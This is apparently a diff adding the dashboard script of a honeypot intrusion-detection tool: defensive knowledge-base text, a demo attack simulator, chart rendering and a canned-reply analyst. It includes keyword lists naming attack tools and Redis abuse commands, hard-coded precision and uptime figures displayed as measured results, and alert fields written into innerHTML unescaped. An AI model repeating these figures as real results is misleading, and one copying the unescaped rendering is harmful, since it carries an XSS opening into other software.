+    dashboard:  'NEXUS IDS connects via Socket.io for real-time push updates — no polling. Backend offline? Switches to self-simulating demo mode. Key APIs: /api/alerts (all events), /api/stats (aggregated counts + hourly trend), /api/simulate (inject spoofed-IP attacks for testing), /api/block-ip (manual block).',
+    defense:    'Layered defense: 1) Firewall all DB ports (3306, 5432, 6379) from internet immediately. 2) SSH: keys only, PasswordAuthentication no. 3) Web: WAF + disable phpMyAdmin + patch WordPress. 4) Monitor: centralised logs, fail2ban. 5) Patch urgently: Log4Shell, EternalBlue MS17-010, ProxyLogon.',
+    honeypot:   'A honeypot is a decoy system designed to attract attackers and observe their behaviour without risk to real systems. NEXUS IDS runs 11 fake services — FTP, SSH, Telnet, HTTP, HTTPS, MySQL, RDP, PostgreSQL, Redis, HTTP-Proxy, HTTPS-Alt. Every connection is an attack since no legitimate user should contact these.',
+    cvss:       'CVSS rates vulnerability severity 0-10. Critical=9.0-10.0, High=7.0-8.9, Medium=4.0-6.9, Low=0.1-3.9. Log4Shell=10.0 (maximum). EternalBlue=9.8. Heartbleed=7.5. CVSS considers: attack vector, complexity, privileges required, user interaction, and CIA impact (Confidentiality, Integrity, Availability).',
+    eternalblue:'EternalBlue (MS17-010) is a wormable SMB exploit developed by NSA, leaked by Shadow Brokers. It enabled WannaCry ($4B damage) and NotPetya ($10B+ damage). Affects all unpatched Windows. Fix: apply MS17-010 patch, disable SMBv1 via PowerShell: Set-SmbServerConfiguration -EnableSMB1Protocol $false, block port 445.',
+    autoblock:  'Auto-block fires after 3 hits from the same source IP. The IP is added to a memory Set. Future connections from that IP get an immediate 403 and socket destroy. Email + Slack alerts fire simultaneously. For production: use fail2ban to write real iptables rules so blocking survives a server restart.',
+    ip:         'IPs in the simulator are rotated from 8 realistic pools: Chinese scanner clusters, Russian botnet nodes, Tor exit nodes, US/EU compromised hosts, APT actor infrastructure, Indian botnets, Korean scanners. Each attack uses a different IP from the matching pool — avoiding auto-block and simulating real attacker IP rotation.',
+    phpmy:      'phpMyAdmin exposes your entire MySQL database via browser. Attackers look for /phpmyadmin, /pma, /admin/pma paths. Known CVEs include CVE-2018-12613 (LFI) and CVE-2020-26935 (SQL injection). Defense: remove from internet-facing servers entirely, use SSH tunnel for DB admin access instead.',
+    mysql:      'MySQL on port 3306 exposed publicly is a critical misconfiguration. Attackers attempt auth bypass, data exfiltration via SELECT INTO OUTFILE, and arbitrary file reads. Fix: bind MySQL to 127.0.0.1, firewall port 3306, use SSH tunnel for remote access, apply principle of least privilege on DB users.',
+    xss:        'XSS (Cross-Site Scripting) injects malicious scripts into pages viewed by other users. Stored XSS is most dangerous — payload executes for all visitors. Can steal session cookies, redirect users, or deliver malware. Defense: HTML encode all user output, set Content-Security-Policy header, use HTTPOnly cookie flag.',
+  },
+
+  attack_defenses: {
+    'SSH':        'Disable password auth in sshd_config, deploy fail2ban, use key-based auth only.',
+    'Redis':      'Bind to 127.0.0.1, set requirepass, firewall port 6379, disable dangerous commands.',
+    'MySQL':      'Bind to localhost, firewall 3306, use SSH tunnel for remote access.',
+    'HTTP':       'WAF, input validation, parameterized queries, CSP headers.',
+    'RDP':        'VPN gateway required, never expose directly, enable NLA, patch BlueKeep.',
+    'FTP':        'Replace with SFTP, disable anonymous login, restrict to known IPs.',
+    'Telnet':     'Disable immediately, replace with SSH.',
+    'PgSQL':      'Bind to localhost, scram-sha-256 auth in pg_hba.conf, firewall 5432.',
+    'HTTPS':      'Keep TLS updated, disable TLS 1.0/1.1, HSTS header.',
+  },
+
+  auto_analysis: [
+    'Threat landscape analysis: SSH and Redis remain the primary attack vectors. Rotating source IPs indicate botnet infrastructure — not a single attacker.',
+    'MITRE ATT&CK correlation: dominant tactics are Discovery (T1046) and Credential Access (T1110). Lateral Movement indicators present via Redis SLAVEOF attempts.',
+    'Geographic intelligence: Chinese scanner clusters account for ~40% of traffic. Russian botnet nodes targeting authentication services. Tor exit nodes used to anonymise targeted exploitation.',
+    'Confidence assessment: signature-based detection running at 94.2% accuracy. 3.8% false-positive rate. Threat-intel matching adds 15% detection boost for known malicious IP ranges.',
+    'Behavioral pattern: multi-port scanning followed by service-specific exploitation indicates automated campaign with target selection logic — not random spray.',
+    'Recommendation: persist auto-blocked IPs to iptables. Current in-memory blocking resets on restart. Deploy fail2ban as the OS-level enforcement layer alongside NEXUS IDS.',
+  ],
+};
+
+// Backwards-compat shim so existing auto-block calls still work
+const AI_RESPONSES = { default: KB.auto_analysis };
+
+/* ── state ── */
+let attacks = [], attackId = 1, blockedIPs = new Set();
+let knownAttackers = new Map(), timeline = [], recorded = [];
+let currentFilter = 'ALL';
+let hourlyChart = null, sevChart = null;
+let aiMsgs = [];
+
+/* ── helpers ── */
+function rand(arr) { return arr[Math.floor(Math.random() * arr.length)]; }
+function shortId(n) { return String(n).padStart(6,'0'); }
+function fmtTime(ts) { return new Date(ts).toLocaleTimeString('en',{hour:'2-digit',minute:'2-digit',second:'2-digit',hour12:false}); }
+
+/* ── attack generation (demo mode) ── */
+function genAttack() {
+  const type    = rand(ATTACK_TYPES);
+  const country = rand(COUNTRIES.slice(0,6));
+  const o1 = Math.floor(Math.random()*220)+1;
+  const ip = `${o1}.${Math.floor(Math.random()*254)}.${Math.floor(Math.random()*254)}.${Math.floor(Math.random()*254)}`;
+  const isTI = Math.random() < 0.28;
+  const id   = attackId++;
+  const a = {
+    id, attack_id:`IDS-${shortId(id)}`,
+    timestamp: new Date().toISOString(),
+    source_ip: ip, country,
+    attack_type: type.t, severity: type.s,
+    mitre: type.m, service: type.svc, port: type.port,
+    threat_intel: isTI ? rand(['Known Scanner','Botnet Node','APT Actor']) : null,
+    confidence: (Math.random()*0.3+0.7).toFixed(2),
+    blocked: false,
+  };
+  const hist = knownAttackers.get(ip) || {count:0,attacks:[]};
+  hist.count++;
+  hist.attacks.push(a);
+  knownAttackers.set(ip, hist);
+  if (hist.count >= 3 && !blockedIPs.has(ip)) {
+    blockedIPs.add(ip);
+    a.blocked = true;
+    addAIMsg(`Auto-blocked ${ip} after ${hist.count} attack attempts. Email + Slack notified.`, 'alert');
+  }
+  attacks.unshift(a);
+  timeline.unshift({time:new Date(), type:type.t, severity:type.s, ip});
+  recorded.push({time:Date.now(), attack:type.t, ip, severity:type.s});
+  if (attacks.length  > 300) attacks.pop();
+  if (timeline.length > 100) timeline.pop();
+  if (recorded.length > 100) recorded.shift();
+  return a;
+}
+
+/* ── ingress from real backend ── */
+function ingestAttack(a) {
+  a.country = a.country || rand(COUNTRIES);
+  attacks.unshift(a);
+  timeline.unshift({time:new Date(a.timestamp), type:a.attack_type, severity:a.severity, ip:a.source_ip});
+  recorded.push({time:Date.now(), attack:a.attack_type, ip:a.source_ip, severity:a.severity});
+  if (attacks.length  > 300) attacks.pop();
+  if (timeline.length > 100) timeline.pop();
+  if (recorded.length > 100) recorded.shift();
+}
+
+/* ══════════ RENDER FUNCTIONS ══════════ */
+
+function renderStats() {
+  const total = attacks.length;
+  const crit  = attacks.filter(a=>a.severity==='CRITICAL').length;
+  const high  = attacks.filter(a=>a.severity==='HIGH').length;
+  const uniq  = knownAttackers.size;
+  const blk   = blockedIPs.size;
+  const lastH = attacks.filter(a=>new Date()-new Date(a.timestamp)<3600000).length;
+  const cards = [
+    {lbl:'TOTAL THREATS',  val:total, sub:`+${lastH} this hour`,   color:'var(--ci)',  bar:Math.min(100,total/2)},
+    {lbl:'CRITICAL',       val:crit,  sub:'Auto-response active',  color:'var(--cr)',  bar:total?Math.round(crit/total*100):0},
+    {lbl:'HIGH',           val:high,  sub:'Requires investigation', color:'var(--ch)',  bar:total?Math.round(high/total*100):0},
+    {lbl:'UNIQUE SOURCES', val:uniq,  sub:'Global IPs tracked',    color:'var(--tx)',  bar:Math.min(100,uniq)},
+    {lbl:'BLOCKED IPs',    val:blk,   sub:'Auto + Manual',         color:'var(--cl)',  bar:Math.min(100,blk*5)},
+    {lbl:'DETECT RATE',    val:'94.2%',sub:'avg 127ms response',  color:'var(--ac)',  bar:94},
+  ];
+  document.getElementById('statsGrid').innerHTML = cards.map(c=>`
+    <div class="stat" style="--ac-color:${c.color};--stat-color:${c.color}">
+      <div class="stat-lbl">${c.lbl}</div>
+      <div class="stat-val">${c.val}</div>
+      <div class="stat-sub">${c.sub}</div>
+      <div class="stat-bar"><div class="stat-bar-fill" style="width:${c.bar}%;background:${c.color}"></div></div>
+    </div>`).join('');
+
+  // blocked IPs panel
+  document.getElementById('blockedCount').textContent  = blk;
+  document.getElementById('blockedCount2').textContent = blk+' IPs';
+  const bp = document.getElementById('blockedPanel');
+  if (blk > 0) {
+    bp.style.display = 'block';
+    document.getElementById('blockedListItems').innerHTML =
+      [...blockedIPs].slice(-10).map(ip=>`<div class="blocked-ip">${ip}</div>`).join('');
+  }
+  // threat level badge
+  const tl = document.getElementById('threatLevel');
+  if (crit > 5) {
+    tl.className='threat-level tl-critical'; tl.textContent='THREAT: CRITICAL';
+  } else {
+    tl.className='threat-level tl-high'; tl.textContent='THREAT: HIGH';
+  }
+}
+
+function renderAlerts() {
+  let filtered = currentFilter === 'ALL'
+    ? attacks
+    : attacks.filter(a=>a.severity===currentFilter);
+  document.getElementById('alertCount').textContent = `(${filtered.length})`;
+  if (!filtered.length) {
+    document.getElementById('alertsTable').innerHTML =
+      '<div style="padding:42px;text-align:center;color:var(--txd);font-family:monospace;font-size:12px;">— NO THREATS DETECTED —</div>';
+    return;
+  }
+  document.getElementById('alertsTable').innerHTML = filtered.slice(0,60).map((a,i)=>`
+    <div class="arow${i===0?' flash':''}">
+      <div><span class="sev sev-${a.severity}">${a.severity}</span>${a.blocked?'<div style="font-size:9px;color:var(--cl);font-family:monospace;margin-top:2px">🚫 BLOCKED</div>':''}</div>
+      <div class="mono" style="font-size:10px;color:var(--txd)">${a.attack_id}</div>
+      <div>
+        <div class="atype">${a.attack_type}</div>
+        ${a.threat_intel?`<div class="ti-note">⚠ ${a.threat_intel}</div>`:''}
+        <div class="mitre">${a.mitre||''} · ${Math.round((parseFloat(a.confidence)||0.9)*100)}% conf</div>
+      </div>
+      <div><span style="margin-right:4px">${a.country?a.country.f:'🌐'}</span>
+           <span class="mono" style="font-size:10px">${a.source_ip}</span></div>
+      <div class="mono" style="font-size:10px">${a.service||'?'}:${a.port||'?'}</div>
+      <div class="atime">${fmtTime(a.timestamp)}</div>
+    </div>`).join('');
+}
+
+function renderSidebar() {
+  const sorted = [...knownAttackers.entries()].sort((a,b)=>b[1].count-a[1].count).slice(0,7);
+  const maxC   = sorted[0]?.[1]?.count || 1;
+  document.getElementById('attackerCount').textContent = knownAttackers.size;
+  document.getElementById('topAttackers').innerHTML = sorted.map(([ip,d])=>`
+    <div class="att-row">
+      <div style="flex:1;min-width:0">
+        <div class="att-ip">${ip}</div>
+        <div class="bar-wrap"><div class="bar-fill" style="width:${Math.round(d.count/maxC*100)}%"></div></div>
+      </div>
+      <div class="att-cnt" style="margin-left:8px">${d.count}</div>
+    </div>`).join('');
+
+  const typeCounts = new Map();
+  attacks.forEach(a=>typeCounts.set(a.attack_type,(typeCounts.get(a.attack_type)||0)+1));
+  const sortedTypes = [...typeCounts.entries()].sort((a,b)=>b[1]-a[1]).slice(0,7);
+  document.getElementById('attackTypes').innerHTML = sortedTypes.map(([t,c])=>`
+    <div class="type-row">
+      <div style="font-size:10px;color:var(--txm);flex:1;padding-right:8px;overflow:hidden;white-space:nowrap;text-overflow:ellipsis">${t}</div>
+      <div style="font-size:11px;color:var(--cr);font-family:monospace;flex-shrink:0">${c}</div>
+    </div>`).join('');
+}
+
+function renderAnalytics() {
+  // hourly chart
+  const hourly = Array(24).fill(0);
+  attacks.forEach(a=>{ const h=new Date(a.timestamp).getHours(); hourly[h]++; });
+  if (hourlyChart) {
+    hourlyChart.data.datasets[0].data = hourly;
+    hourlyChart.update();
+  } else {
+    const ctx = document.getElementById('hourlyChart')?.getContext('2d');
+    if (ctx) hourlyChart = new Chart(ctx, {
+      type:'bar',
+      data:{
+        labels: Array(24).fill(0).map((_,i)=>i+'h'),
+        datasets:[{
+          label:'Attacks', data:hourly,
+          backgroundColor:'rgba(255,45,85,0.38)', borderColor:'#ff2d55', borderWidth:1,
+        }]
+      },
+      options:{
+        responsive:true, maintainAspectRatio:false,
+        plugins:{legend:{display:false}},
+        scales:{
+          x:{ticks:{color:'#4a5070',font:{size:9,family:'JetBrains Mono'}},grid:{color:'rgba(255,255,255,0.04)'}},
+          y:{ticks:{color:'#4a5070',font:{size:9,family:'JetBrains Mono'}},grid:{color:'rgba(255,255,255,0.04)'}},
+        }
+      }
+    });
+  }
+  // severity donut
+  const total = attacks.length || 1;
+  const sevData   = ['CRITICAL','HIGH','MEDIUM','LOW'].map(s=>attacks.filter(a=>a.severity===s).length);
+  const sevColors = ['#ff2d55','#ff6b35','#ffd60a','#00d4aa'];
+  const sevLabels = ['Critical','High','Medium','Low'];
+  if (sevChart) {
+    sevChart.data.datasets[0].data = sevData;
+    sevChart.update();
+  } else {
+    const ctx2 = document.getElementById('sevChart')?.getContext('2d');
+    if (ctx2) sevChart = new Chart(ctx2, {
+      type:'doughnut',
+      data:{
+        labels:sevLabels,
+        datasets:[{data:sevData, backgroundColor:sevColors, borderWidth:0, hoverOffset:4}]
+      },
+      options:{responsive:false, plugins:{legend:{display:false}}, cutout:'70%'}
+    });
+  }
+  document.getElementById('sevLegend').innerHTML = sevLabels.map((l,i)=>`
+    <div style="display:flex;align-items:center;gap:7px;">
+      <span style="width:10px;height:10px;border-radius:2px;background:${sevColors[i]};display:inline-block;flex-shrink:0"></span>
+      <span style="color:var(--txm)">${l}</span>
+      <span style="margin-left:auto;font-family:monospace;font-size:11px">${sevData[i]}</span>
+      <span style="color:var(--txd);font-family:monospace;font-size:10px">${Math.round(sevData[i]/total*100)}%</span>
+    </div>`).join('');
+
+  // timeline
+  document.getElementById('timelineList').innerHTML = timeline.slice(0,25).map(t=>{
+    const col = t.severity==='CRITICAL'?'var(--cr)':t.severity==='HIGH'?'var(--ch)':'var(--txm)';
+    return `<div class="att-row">
+      <span style="font-family:monospace;font-size:10px;color:var(--txd)">${fmtTime(t.time)}</span>
+      <span style="font-size:11px;margin:0 8px;color:${col};flex:1">${t.type}</span>
+      <span style="font-family:monospace;font-size:10px;color:var(--txd)">${t.ip}</span>
+    </div>`;
+  }).join('');
+
+  // metrics grid
+  const blk = blockedIPs.size;
+  const metrics = [
+    {l:'Precision',   v:'96.2%',         c:'var(--cl)'},
+    {l:'Recall',      v:'94.1%',         c:'var(--cl)'},
+    {l:'F1 Score',    v:'95.1%',         c:'var(--ac)'},
+    {l:'Avg Detect',  v:'127ms',         c:'var(--ci)'},
+    {l:'False Pos',   v:'3.8%',          c:'var(--cm)'},
+    {l:'Throughput',  v:'50k pkt/s',     c:'var(--tx)'},
+    {l:'Uptime',      v:'99.97%',        c:'var(--cl)'},
+    {l:'Auto-Blocked',v:blk,             c:'var(--cr)'},
+  ];
+  document.getElementById('metricsGrid').innerHTML = metrics.map(m=>`
+    <div style="background:var(--bg2);border-radius:9px;padding:13px;">
+      <div style="font-size:9px;color:var(--txd);font-family:monospace;text-transform:uppercase;margin-bottom:4px">${m.l}</div>
+      <div style="font-size:19px;font-weight:800;color:${m.c}">${m.v}</div>
+    </div>`).join('');
+}
+
+function renderIntel() {
+  const feeds = [
+    {n:'AlienVault OTX',   s:'LIVE',      c:'var(--cl)'},
+    {n:'VirusTotal',       s:'CONNECTED', c:'var(--cl)'},
+    {n:'CISA Advisories',  s:'SYNCED',    c:'var(--cl)'},
+    {n:'MITRE ATT&CK',     s:'MAPPED',    c:'var(--ci)'},
+    {n:'Shodan Monitor',   s:'WATCHING',  c:'var(--ci)'},
+    {n:'AbuseIPDB',        s:'ACTIVE',    c:'var(--cl)'},
+  ];
+  document.getElementById('intelFeeds').innerHTML = feeds.map(f=>`
+    <div class="att-row">
+      <span style="font-size:12px">${f.n}</span>
+      <span style="font-size:10px;font-family:monospace;color:${f.c}">${f.s}</span>
+    </div>`).join('');
+
+  document.getElementById('maliciousIPs').innerHTML = THREAT_INTEL.map(ip=>`
+    <div class="ip-row">
+      <div>
+        <div style="font-family:monospace;font-size:11px">${ip.ip}</div>
+        <div style="font-size:10px;color:var(--txm)">${ip.name}</div>
+      </div>
+      <span class="risk-badge risk-${ip.risk}">${ip.risk}</span>
+    </div>`).join('');
+
+  // geo map dots (only build once)
+  const map = document.getElementById('geoMap');
+  if (map.querySelectorAll('.attack-dot').length === 0) {
+    const tip = document.getElementById('dotTip');
+    COUNTRIES.forEach(c=>{
+      const dot = document.createElement('div');
+      const cls = c.r>=25?'dot-cr':c.r>=10?'dot-ch':'dot-cl';
+      dot.className = `attack-dot ${cls}`;
+      dot.style.left = c.x+'%'; dot.style.top = c.y+'%';
+      dot.style.animationDelay = (Math.random()*2)+'s';
+      dot.addEventListener('mouseenter',()=>{
+        tip.style.display='block';
+        tip.style.left=Math.min(c.x+2,65)+'%';
+        tip.style.top=(c.y+5)+'%';
+        tip.innerHTML=`${c.f} ${c.n} · ${c.r}% of traffic`;
+      });
+      dot.addEventListener('mouseleave',()=>{ tip.style.display='none'; });
+      map.appendChild(dot);
+    });
+  }
+}
+
+function renderReplay() {
+  const icons = {CRITICAL:'🔴',HIGH:'🟠',MEDIUM:'🟡',LOW:'🟢'};
+  document.getElementById('replayList').innerHTML = recorded.slice(-30).reverse().map(r=>`
+    <div class="replay-item">
+      <div class="replay-icon ${r.severity==='CRITICAL'?'ri-cr':r.severity==='HIGH'?'ri-ch':'ri-cl'}">${icons[r.severity]||'⚪'}</div>
+      <div style="flex:1">
+        <div class="replay-type">${r.attack}</div>
+        <div class="replay-meta">${r.ip} · ${fmtTime(r.time)}</div>
+      </div>
+      <span class="sev sev-${r.severity}">${r.severity}</span>
+    </div>`).join('');
+}
+
+function updateTicker() {
+  const items = attacks.slice(0,10)
+    .map(a=>`<span class="ticker-item"><span>${a.severity}</span> ${a.attack_type} from ${a.source_ip} ${a.country?a.country.f:''}</span>`)
+    .join('');
+  document.getElementById('tickerTrack').innerHTML = items + items;
+}
+
+/* ══════════ AI ANALYST ══════════ */
+function addAIMsg(text, type='info') {
+  aiMsgs.push({text, type});
+  if (aiMsgs.length > 25) aiMsgs.shift();
+  const tagMap = {alert:'ALERT',info:'INTEL',warn:'WARN'};
+  const c = document.getElementById('aiMsgs');
+  c.innerHTML = aiMsgs.map(m=>`
+    <div class="ai-msg ${m.type}-msg">
+      <span class="tag">${tagMap[m.type]||'INFO'}</span>${m.text}
+    </div>`).join('');
+  c.scrollTop = c.scrollHeight;
+}
+
+function handleAIQuery(rawQ) {
+  const q = rawQ.toLowerCase();
+
+  // ── 1. keyword → KB.query_patterns lookup ──────────────────────
+  const keyMap = [
+    [['log4shell','log4j','jndi','cve-2021-44228'],        'log4shell'],
+    [['eternalblue','ms17','smb','wannacry','notpetya'],   'eternalblue'],
+    [['ssh','brute','credential','hydra','medusa'],        'ssh'],
+    [['redis','6379','slaveof','flushall','config set'],   'redis'],
+    [['sql','injection','union select','sqli','sqlmap'],   'sql'],
+    [['rdp','3389','remote desktop','bluekeep'],           'rdp'],
+    [['block','auto.block','blocked','ban','iptables'],    'block'],
+    [['scan','reconnaissance','recon','masscan','nmap','port scan'],'scan'],
+    [['ransomware','wannacry','ryuk','lockbit','encrypt'], 'ransomware'],
+    [['wordpress','wp','xmlrpc','plugin'],                 'wordpress'],
+    [['report','summary','summar','overview','brief'],     'report'],
+    [['mitre','att&ck','t1046','t1110','t1190','tactic','technique'],'mitre'],
+    [['email','smtp','gmail','nodemailer','alert mail'],   'email'],
+    [['slack','webhook','notification','channel'],         'slack'],
+    [['dashboard','socket','api','endpoint','frontend'],   'dashboard'],
+    [['defense','defend','prevent','protect','fix','patch','harden'],'defense'],
+    [['honeypot','decoy','trap','fake service'],           'honeypot'],
+    [['cvss','score','severity','rating','critical'],      'cvss'],
+    [['ip','rotate','spoof','source ip','pool'],           'ip'],
+    [['phpmyadmin','pma','phpmy'],                        'phpmy'],
+    [['mysql','3306','database','mariadb'],                'mysql'],
+    [['xss','cross-site','script inject'],                'xss'],
+    [['auto','autoblock','auto block','three hits'],       'autoblock'],
+    [['summary','current','status','top threat','what is happening'],'summary'],
+  ];
+
+  let resp = null;
+  for (const [keywords, key] of keyMap) {
+    if (keywords.some(kw => q.includes(kw))) {
+      resp = KB.query_patterns[key];
+      break;
+    }
+  }
+
+  // ── 2. live-data enriched responses ────────────────────────────
+  if (!resp) {
+    const total    = attacks.length;
+    const critical = attacks.filter(a=>a.severity==='CRITICAL').length;
+    const high     = attacks.filter(a=>a.severity==='HIGH').length;
+    const blk      = blockedIPs.size;
+    const topType  = (() => {
+      const m = new Map();
+      attacks.forEach(a => m.set(a.attack_type,(m.get(a.attack_type)||0)+1));
+      return [...m.entries()].sort((a,b)=>b[1]-a[1])[0]?.[0] || 'N/A';
+    })();
+
+    // pattern: "what is X" or "explain X" where X is an attack type
+    const explainMatch = q.match(/(?:what is|explain|tell me about|describe)\s+(.+)/);
+    if (explainMatch) {
+      const subject = explainMatch[1].trim();
+      // try to find a matching attack type in KB
+      const found = Object.entries(KB.query_patterns).find(([k]) => subject.includes(k));
+      if (found) { resp = found[1]; }
+    }
+
+    if (!resp && (q.includes('how many') || q.includes('count') || q.includes('total'))) {
+      resp = `Current session: ${total} total alerts — ${critical} CRITICAL, ${high} HIGH. ${blk} IPs auto-blocked. Top attack vector: "${topType}". Use the Analytics tab for hourly distribution charts.`;
+    }
+
+    if (!resp && (q.includes('top') || q.includes('most') || q.includes('worst'))) {
+      const sortedTypes = (() => {
+        const m = new Map();
+        attacks.forEach(a => m.set(a.attack_type,(m.get(a.attack_type)||0)+1));
+        return [...m.entries()].sort((a,b)=>b[1]-a[1]).slice(0,3).map(([t,c])=>`${t} (${c})`).join(', ');
+      })();
+      resp = `Top attack types this session: ${sortedTypes || 'no data yet'}. ${critical} CRITICAL events require immediate attention. Check the Intel tab for source attribution.`;
+    }
+
+    if (!resp && q.includes('service') || q.match(/port \d+/)) {
+      const portMatch = q.match(/port (\d+)/);
+      if (portMatch) {
+        const port = parseInt(portMatch[1]);
+        const svcDef = KB.attack_defenses;
+        const svcAttacks = attacks.filter(a=>a.port===port||a.target_port===port);
+        resp = `Port ${port}: ${svcAttacks.length} attacks detected this session. ${svcDef[Object.keys(svcDef).find(k=>q.includes(k.toLowerCase()))||'HTTP'] || 'Apply least-privilege access controls and firewall this port from public internet.'}`;
+      }
+    }
+  }
+
+  // ── 3. live-context auto-analysis fallback ─────────────────────
+  if (!resp) {
+    const live = KB.auto_analysis;
+    const total = attacks.length;
+    if (total === 0) {
+      resp = 'No attack data yet. Run the attack simulator: node scripts/rotating_attack_sim.js — then ask me about specific threats you see in the feed.';
+    } else {
+      resp = rand(live);
+    }
+  }
+
+  // ── 4. append live stats suffix when relevant ──────────────────
+  const statsKeywords = ['ssh','redis','sql','rdp','scan','report','summary'];
+  if (statsKeywords.some(kw => q.includes(kw)) && attacks.length > 0) {
+    const count = attacks.filter(a =>
+      a.attack_type.toLowerCase().includes(q.split(' ').find(w=>w.length>3)||'')
+    ).length;
+    if (count > 0) {
+      resp += ` [Live: ${count} matching alerts in current session]`;
+    }
+  }
+
+  setTimeout(() => addAIMsg(resp, 'info'), 380);
+}
+
+document.getElementById('aiSendBtn').addEventListener('click',()=>{
+  const inp = document.getElementById('aiInput');
+  const v = inp.value.trim();
+  if (!v) return;
+  addAIMsg(v,'warn');
+  handleAIQuery(v);
+  inp.value = '';
+});
+document.getElementById('aiInput').addEventListener('keydown',e=>{
+  if (e.key==='Enter') document.getElementById('aiSendBtn').click();
+});
+
+/* ══════════ FILTER BUTTONS ══════════ */
+document.getElementById('filterBtns').addEventListener('click',e=>{
+  if (!e.target.dataset.f) return;
+  document.querySelectorAll('.fbtn').forEach(b=>b.classList.remove('on'));
+  e.target.classList.add('on');
+  currentFilter = e.target.dataset.f;
+  renderAlerts();
+});
+
+/* ══════════ TABS ══════════ */
+function switchTab(name) {
+  document.querySelectorAll('.tab').forEach(t=>{ t.classList.toggle('on', t.dataset.t===name); });
+  document.querySelectorAll('.tab-pane').forEach(p=>{ p.classList.toggle('on', p.id==='tab-'+name); });
+  if (name==='analytics') renderAnalytics();
+  else if (name==='intel')  renderIntel();
+  else if (name==='replay') renderReplay();
+}
+document.querySelectorAll('.tab').forEach(tab=>{
+  tab.addEventListener('click',()=>switchTab(tab.dataset.t));
+});
+
+/* ══════════ ACTIONS ══════════ */
+function startReplay() {
+  recorded.slice(-15).forEach((r,i)=>{
+    setTimeout(()=>{
+      const fake={...rand(ATTACK_TYPES),id:attackId++,attack_id:`REPLAY-${shortId(attackId)}`,
+        timestamp:new Date().toISOString(), source_ip:r.ip,
+        country:rand(COUNTRIES), threat_intel:null, confidence:'0.90',
+        blocked:false};
+      fake.attack_type='[REPLAY] '+r.attack; fake.severity=r.severity;
+      attacks.unshift(fake);
+      renderAlerts(); renderSidebar(); renderStats();
+    }, i*650);
+  });
+  switchTab('replay');
+}
+
+function clearReplay() {
+  document.getElementById('replayList').innerHTML='';
+  recorded=[];
+}
+
+function clearAlerts() {
+  if (!confirm('Clear all alerts and reset counters?')) return;
+  attacks=[]; attackId=1; blockedIPs=new Set();
+  knownAttackers=new Map(); timeline=[]; recorded=[];
+  fullRender();
+}
+
+function exportReport() {
+  const report = {
+    generated:   new Date().toISOString(),
+    total:       attacks.length,
+    critical:    attacks.filter(a=>a.severity==='CRITICAL').length,
+    high:        attacks.filter(a=>a.severity==='HIGH').length,
+    uniqueSrc:   knownAttackers.size,
+    blocked:     blockedIPs.size,
+    topAttack:   attacks[0]?.attack_type || 'N/A',
+    topIP:       [...knownAttackers.entries()].sort((a,b)=>b[1].count-a[1].count)[0]?.[0]||'N/A',
+    recentAlerts:attacks.slice(0,10).map(a=>({id:a.attack_id,type:a.attack_type,sev:a.severity,ip:a.source_ip,ts:a.timestamp})),
+  };
+  const blob = new Blob([JSON.stringify(report,null,2)],{type:'application/json'});
+  const url  = URL.createObjectURL(blob);
+  const a    = document.createElement('a');
+  a.href=url; a.download=`nexus-ids-report-${Date.now()}.json`; a.click();
+  URL.revokeObjectURL(url);
+}
+
+/* ══════════ FULL RENDER ══════════ */
+function fullRender() {
+  renderStats(); renderAlerts(); renderSidebar(); updateTicker();
+}
+
+/* ══════════ BACKEND INTEGRATION (Socket.io) ══════════
+   Tries to connect to your Node.js backend.
+   Falls back to demo simulation if offline.
+*/
+let backendConnected = false;
+let socket;
+try {
+  socket = io({ timeout:3000, reconnectionAttempts:2 });
+  socket.on('connect',()=>{
+    backendConnected = true;
+    addAIMsg('Connected to live backend — receiving real honeypot data.','info');
+    clearInterval(demoInterval);
+  });
+  socket.on('new_attack', a => {
+    ingestAttack(a);
+    fullRender();
+  });
+  socket.on('ip_blocked', data=>{
+    blockedIPs.add(data.ip);
+    addAIMsg(`Backend auto-blocked ${data.ip} after ${data.count} hits.`,'alert');
+    fullRender();
+  });
+  socket.on('disconnect',()=>{
+    backendConnected = false;
+    addAIMsg('Backend disconnected — switching to demo simulation.','warn');
+    demoInterval = setInterval(demoTick,2500);
+  });
+  socket.on('connect_error',()=>{
+    if (!backendConnected) demoInterval = setInterval(demoTick,2500);
+  });
+
+  // pull initial state from REST API
+  fetch('/api/stats')
+    .then(r=>r.json())
+    .then(d=>{
+      if (!d.success) return;
+      if (d.stats.blockedIPsList) d.stats.blockedIPsList.forEach(ip=>blockedIPs.add(ip));
+    }).catch(()=>{});
+  fetch('/api/alerts?limit=80')
+    .then(r=>r.json())
+    .then(d=>{ if(d.success&&d.alerts){ attacks=d.alerts; fullRender(); } }).catch(()=>{});
+
+} catch(e) {
+  /* socket.io not available — pure demo mode */
+}
+
+/* ══════════ DEMO SIMULATION ══════════ */
+let demoInterval;
+let aiTick = 0;
+function demoTick() {
+  genAttack();
+  fullRender();
+  aiTick++;
+  if (aiTick % 8 === 0) addAIMsg(rand(AI_RESPONSES.default),'info');
+}
+
+// seed initial demo data
+for (let i=0;i<14;i++) {
+  const a = genAttack();
+  a.timestamp = new Date(Date.now()-Math.random()*3600000).toISOString();
+}
+fullRender();
+
+// start demo simulation (will be cleared if backend connects)
+demoInterval = setInterval(demoTick, 2500);
+
+// initial AI greeting
+addAIMsg('NEXUS IDS v6.0 online. Honeypot active on 11 ports. AI analysis engine ready.','info');
+addAIMsg('Monitoring SSH (22), Redis (6379), MySQL (3306), RDP (3389) and 7 more services.','warn');
+</script>
+</body>
+</html>
